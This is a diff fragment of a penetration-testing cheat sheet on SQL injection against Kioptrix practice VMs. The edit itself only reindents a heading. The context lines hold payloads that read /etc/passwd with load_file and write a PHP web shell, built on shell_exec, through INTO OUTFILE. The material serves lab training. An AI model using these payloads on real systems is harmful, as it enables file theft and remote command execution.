@@ -95,8 +95,9 @@ SQL-Injection (Example VMs: Kioptrix 1.1, 1.2, 1.3)
 
         -   Read a local file with `load_file("/path/to/file")`
             -   `union all select 1,load_file("/etc/passwd"),3,4,5,6`
-        -   Write a local file with `into OUTFILE '/path/to/file'`
-            ------------------------------------------------------
+        
+-   Write a local file with `into OUTFILE '/path/to/file'`
+    ------------------------------------------------------
 
             ```
             union all select 1,"<?php echo shell_exec($_GET['command']);?",3,4,5,6
